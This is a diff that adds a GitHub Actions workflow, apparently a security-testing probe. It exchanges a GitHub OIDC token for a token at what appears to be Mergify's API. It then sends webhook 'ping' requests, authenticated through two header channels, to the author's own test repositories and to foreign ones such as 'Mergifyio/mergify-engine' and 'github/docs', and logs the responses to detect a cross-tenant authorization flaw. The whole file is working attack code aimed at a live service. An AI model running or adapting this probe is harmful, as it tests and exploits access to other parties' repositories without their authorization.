@@ -1,0 +1,37 @@
+name: buildkite-channel-probe
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            const API='https://api.mergify.com/v1';
+            const tok = await core.getIDToken('https://api.mergify.com');
+            const ex = await fetch(`${API}/ci/oidc/exchange`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({id_token:tok})});
+            const exb = await ex.text();
+            console.log(`BK exchange -> ${ex.status}`);
+            if(!ex.ok){ console.log(`BK exchange_body ${exb.slice(0,200)}`); return; }
+            const mt = JSON.parse(exb).token;
+            const wh = (o,r)=>`${API}/ci/${encodeURIComponent(o)}/repositories/${encodeURIComponent(r)}/buildkite/webhooks`;
+            const body = JSON.stringify({event:'ping'});
+            const targets = [
+              ['OWN-A',       'aryan-mrrobot','mergify-sectest-a'],
+              ['OWN-A-victim','aryan-mrrobot','victim-repo'],
+              ['FOREIGN-mergifyio','Mergifyio','mergify-engine'],
+              ['FOREIGN-github','github','docs'],
+            ];
+            for(const [n,o,r] of targets){
+              // channel 1: X-Buildkite-Token
+              const a = await fetch(wh(o,r),{method:'POST',headers:{'Content-Type':'application/json','X-Buildkite-Token':mt},body});
+              const at=(await a.text()).slice(0,100).replace(/\s+/g,' ');
+              console.log(`BK hdr ${n} -> ${a.status} :: ${at}`);
+              // channel 2: Authorization Bearer on the same endpoint
+              const b = await fetch(wh(o,r),{method:'POST',headers:{'Content-Type':'application/json','Authorization':`Bearer ${mt}`},body});
+              const bt=(await b.text()).slice(0,100).replace(/\s+/g,' ');
+              console.log(`BK bearer ${n} -> ${b.status} :: ${bt}`);
+            }
